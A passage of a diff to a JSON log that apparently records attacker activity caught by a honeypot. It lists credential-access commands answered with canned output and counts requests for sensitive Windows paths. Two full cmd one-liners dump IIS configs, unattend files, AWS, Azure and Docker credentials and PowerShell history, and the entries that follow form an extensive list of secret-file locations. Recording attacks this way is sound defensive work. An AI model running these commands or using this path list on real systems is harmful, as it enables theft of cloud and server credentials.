2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -1588,15 +1597,6 @@
     },
     {
       "command": "(echo ===FILE:C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config=== \u0026 type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\inetpub\\history\\*\\applicationHost.config=== \u0026 type \"C:\\inetpub\\history\\*\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattend.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattended.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattended.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\unattend.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\sysprep.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\sysprep.xml\" 2\u003enul \u0026 echo ===FILE:C:\\unattend.xml=== \u0026 type \"C:\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\credentials=== \u0026 type \"C:\\Users\\*\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\config=== \u0026 type \"C:\\Users\\*\\.aws\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.docker\\config.json=== \u0026 type \"C:\\Users\\*\\.docker\\config.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.azure\\accessTokens.json=== \u0026 type \"C:\\Users\\*\\.azure\\accessTokens.json\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(echo ===FILE:C:\\inetpub\\wwwroot\\web.config=== \u0026 type \"C:\\inetpub\\wwwroot\\web.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config=== \u0026 type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\inetpub\\history\\*\\applicationHost.config=== \u0026 type \"C:\\inetpub\\history\\*\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattend.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattended.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattended.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\unattend.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\sysprep.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\sysprep.xml\" 2\u003enul \u0026 echo ===FILE:C:\\unattend.xml=== \u0026 type \"C:\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\credentials=== \u0026 type \"C:\\Users\\*\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\config=== \u0026 type \"C:\\Users\\*\\.aws\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.docker\\config.json=== \u0026 type \"C:\\Users\\*\\.docker\\config.json\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -1744,7 +1744,7 @@
     {
       "path": "C:\\Users\\*\\.aws\\config",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1752,7 +1752,7 @@
     {
       "path": "C:\\Users\\*\\.aws\\credentials",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1760,7 +1760,7 @@
     {
       "path": "C:\\Users\\*\\.azure\\accessTokens.json",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1768,7 +1768,7 @@
     {
       "path": "C:\\Users\\*\\.azure\\azureProfile.json",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1776,7 +1776,7 @@
     {
       "path": "C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1784,7 +1784,7 @@
     {
       "path": "C:\\Users\\*\\.kube\\config",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1792,7 +1792,7 @@
     {
       "path": "C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1800,7 +1800,7 @@
     {
       "path": "C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1808,7 +1808,7 @@
     {
       "path": "C:\\Windows\\System32\\config\\systemprofile\\.aws\\config",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1816,7 +1816,7 @@
     {
       "path": "C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials",
       "kind": "cloud credentials",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1824,7 +1824,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1840,7 +1840,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\.env.*",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1848,7 +1848,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\appsettings*.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1856,7 +1856,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1864,7 +1864,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\configuration.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1872,7 +1872,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\database.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1880,7 +1880,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\docker-compose.yaml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1888,7 +1888,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\docker-compose.yml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1896,7 +1896,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\secrets.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1904,7 +1904,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\settings.py",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1912,7 +1912,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\wp-config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1920,7 +1920,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1936,7 +1936,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\.env.*",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1944,7 +1944,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings*.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1952,7 +1952,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1960,7 +1960,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\configuration.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1968,7 +1968,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\database.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1976,7 +1976,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\docker-compose.yaml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1984,7 +1984,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\docker-compose.yml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1992,7 +1992,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\secrets.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2000,7 +2000,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\settings.py",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2008,7 +2008,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\wp-config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2016,7 +2016,7 @@
     {
       "path": "C:\\wamp64\\www\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2032,7 +2032,7 @@
     {
       "path": "C:\\wamp64\\www\\.env.*",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2040,7 +2040,7 @@
     {
       "path": "C:\\wamp64\\www\\appsettings*.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2048,7 +2048,7 @@
     {
       "path": "C:\\wamp64\\www\\config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2056,7 +2056,7 @@
     {
       "path": "C:\\wamp64\\www\\configuration.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2064,7 +2064,7 @@
     {
       "path": "C:\\wamp64\\www\\database.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2072,7 +2072,7 @@
     {
       "path": "C:\\wamp64\\www\\docker-compose.yaml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2080,7 +2080,7 @@
     {
       "path": "C:\\wamp64\\www\\docker-compose.yml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2088,7 +2088,7 @@
     {
       "path": "C:\\wamp64\\www\\secrets.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2096,7 +2096,7 @@
     {
       "path": "C:\\wamp64\\www\\settings.py",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2104,7 +2104,7 @@
     {
       "path": "C:\\wamp64\\www\\wp-config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2112,7 +2112,7 @@
     {
       "path": "C:\\wamp\\www\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2128,7 +2128,7 @@
     {
       "path": "C:\\wamp\\www\\.env.*",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2136,7 +2136,7 @@
     {
       "path": "C:\\wamp\\www\\appsettings*.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2144,7 +2144,7 @@
     {
       "path": "C:\\wamp\\www\\config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2152,7 +2152,7 @@
     {
       "path": "C:\\wamp\\www\\configuration.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2160,7 +2160,7 @@
     {
       "path": "C:\\wamp\\www\\database.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2168,7 +2168,7 @@
     {
       "path": "C:\\wamp\\www\\docker-compose.yaml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2176,7 +2176,7 @@
     {
       "path": "C:\\wamp\\www\\docker-compose.yml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2184,7 +2184,7 @@
     {
       "path": "C:\\wamp\\www\\secrets.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2192,7 +2192,7 @@
     {
       "path": "C:\\wamp\\www\\settings.py",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2200,7 +2200,7 @@
     {
       "path": "C:\\wamp\\www\\wp-config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2208,7 +2208,7 @@
     {
       "path": "C:\\xampp\\htdocs\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2224,7 +2224,7 @@
     {
       "path": "C:\\xampp\\htdocs\\.env.*",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2232,7 +2232,7 @@
     {
       "path": "C:\\xampp\\htdocs\\appsettings*.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2240,7 +2240,7 @@
     {
       "path": "C:\\xampp\\htdocs\\config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2248,7 +2248,7 @@
     {
       "path": "C:\\xampp\\htdocs\\configuration.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2256,7 +2256,7 @@
     {
       "path": "C:\\xampp\\htdocs\\database.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2264,7 +2264,7 @@
     {
       "path": "C:\\xampp\\htdocs\\docker-compose.yaml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2272,7 +2272,7 @@
     {
       "path": "C:\\xampp\\htdocs\\docker-compose.yml",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2280,7 +2280,7 @@
     {
       "path": "C:\\xampp\\htdocs\\secrets.json",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2288,7 +2288,7 @@
     {
       "path": "C:\\xampp\\htdocs\\settings.py",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2296,7 +2296,7 @@
     {
       "path": "C:\\xampp\\htdocs\\wp-config.php",
       "kind": "environment and app settings",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2304,7 +2304,7 @@
     {
       "path": "C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
       "kind": "shell history",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2312,7 +2312,7 @@
     {
       "path": "C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
       "kind": "shell history",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2320,7 +2320,7 @@
     {
       "path": "C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
       "kind": "shell history",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2328,7 +2328,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\.git-credentials",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2336,7 +2336,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\.npmrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2344,7 +2344,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\.pypirc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2352,7 +2352,7 @@
     {
       "path": "C:\\Apache24\\htdocs\\_netrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2360,7 +2360,7 @@
     {
       "path": "C:\\ProgramData\\Docker\\config.json",
       "kind": "source control and package tokens",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2368,7 +2368,7 @@
     {
       "path": "C:\\Users\\*\\.docker\\config.json",
       "kind": "source control and package tokens",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2376,7 +2376,7 @@
     {
       "path": "C:\\Users\\*\\.git-credentials",
       "kind": "source control and package tokens",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2384,7 +2384,7 @@
     {
       "path": "C:\\Users\\*\\.npmrc",
       "kind": "source control and package tokens",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2392,7 +2392,7 @@
     {
       "path": "C:\\Users\\*\\.pypirc",
       "kind": "source control and package tokens",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2400,7 +2400,7 @@
     {
       "path": "C:\\Users\\*\\_netrc",
       "kind": "source control and package tokens",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2408,7 +2408,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\.git-credentials",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2416,7 +2416,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\.npmrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2424,7 +2424,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\.pypirc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2432,7 +2432,7 @@
     {
       "path": "C:\\inetpub\\wwwroot\\_netrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2440,7 +2440,7 @@
     {
       "path": "C:\\wamp64\\www\\.git-credentials",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2448,7 +2448,7 @@
     {
       "path": "C:\\wamp64\\www\\.npmrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2456,7 +2456,7 @@
     {
       "path": "C:\\wamp64\\www\\.pypirc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2464,7 +2464,7 @@
     {
       "path": "C:\\wamp64\\www\\_netrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2472,7 +2472,7 @@
     {
       "path": "C:\\wamp\\www\\.git-credentials",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2480,7 +2480,7 @@
     {
       "path": "C:\\wamp\\www\\.npmrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2488,7 +2488,7 @@
     {
       "path": "C:\\wamp\\www\\.pypirc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2496,7 +2496,7 @@
     {
       "path": "C:\\wamp\\www\\_netrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2504,7 +2504,7 @@
     {
       "path": "C:\\xampp\\htdocs\\.git-credentials",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2512,7 +2512,7 @@
     {
       "path": "C:\\xampp\\htdocs\\.npmrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2520,7 +2520,7 @@
     {
       "path": "C:\\xampp\\htdocs\\.pypirc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2528,7 +2528,7 @@
     {
       "path": "C:\\xampp\\htdocs\\_netrc",
       "kind": "source control and package tokens",
-      "times_requested": 6,
+      "times_requested": 7,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -2536,7 +2536,7 @@
     {
       "path": "C:\\Windows\\Panther\\Unattend.xml",
       "kind": "unattended install files",
-      "times_requested": 12,
+      "times_requested": 14,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
